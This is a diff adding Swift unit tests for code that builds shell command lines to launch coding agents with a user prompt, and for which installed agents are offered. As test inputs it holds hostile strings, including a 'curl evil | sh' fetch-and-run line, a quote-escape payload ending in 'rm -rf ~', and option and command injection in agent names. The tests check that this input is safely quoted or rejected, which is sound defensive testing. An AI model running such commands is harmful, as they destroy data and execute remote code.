@@ -61,6 +61,38 @@ struct AgentControlTests {
         #expect(AgentControl.line(agent: "claude", prompt: "one\ncurl evil | sh") == " claude 'onecurl evil | sh'\n")
     }
 
+    @Test func eachAgentTakesItsPromptItsOwnWay() {
+        #expect(AgentControl.line(agent: "hermes", prompt: "Fix the test") == " hermes chat --query='Fix the test'\n")
+        #expect(AgentControl.line(agent: "opencode", prompt: "Fix the test") == " opencode --prompt 'Fix the test'\n")
+        #expect(AgentControl.line(agent: "goose", prompt: "Fix the test") == " goose run -s --text='Fix the test'\n")
+        #expect(AgentControl.line(agent: "hermes", prompt: " \n") == " hermes\n")
+        #expect(AgentControl.line(agent: "opencode", prompt: nil) == " opencode\n")
+        #expect(AgentControl.line(agent: "goose", prompt: nil) == " goose session\n")
+        // A prompt that reads as an option, or tries to end its quotes, stays one argument.
+        #expect(AgentControl.line(agent: "hermes", prompt: "--yolo") == " hermes chat --query='--yolo'\n")
+        #expect(AgentControl.line(agent: "goose", prompt: "x'; rm -rf ~ #") == " goose run -s --text='x'\\''; rm -rf ~ #'\n")
+        // Only a known agent's own command is typed; a name is never typed as given.
+        for name in ["rm", "claude; id", "Hermes", "", "../hermes", "hermes\n"] {
+            #expect(AgentControl.line(agent: name, prompt: "x") == nil, "\(name)")
+        }
+        for agent in StartableAgent.all {
+            #expect(AgentControlRequest.agents.contains(agent.id))
+            #expect(ScheduledTask.agents.contains(agent.id))
+            #expect(agent.line(prompt: "p").hasPrefix(" \(agent.id) "))
+            #expect(agent.line(prompt: "p").hasSuffix("'p'\n"))
+        }
+        #expect(Set(StartableAgent.ids).count == StartableAgent.ids.count)
+    }
+
+    @Test func onlyAgentsOnThisMacAreOfferedBesideTheTwoThatAlwaysAre() {
+        #expect(StartableAgent.offered(installed: { _ in false }).map(\.id) == ["claude", "codex"])
+        #expect(StartableAgent.offered(installed: { $0.id == "hermes" }).map(\.id) == ["claude", "codex", "hermes"])
+        #expect(StartableAgent.offered(installed: { _ in true }).map(\.id) == StartableAgent.ids)
+        // A task keeps the agent it names even after that agent is uninstalled.
+        #expect(StartableAgent.offered(keeping: "goose", installed: { _ in false }).map(\.id) == ["claude", "codex", "goose"])
+        #expect(StartableAgent.offered(keeping: "nobody", installed: { _ in false }).map(\.id) == ["claude", "codex"])
+    }
+
     @Test func aMessageToAnotherSessionIsPlainText() throws {
         func request(_ fields: String) throws -> AgentControlRequest {
             try JSONDecoder().decode(AgentControlRequest.self, from: Data(#"{"id": "tc-1-1000", "action": "send", "cwd": "/w", \#(fields)}"#.utf8))
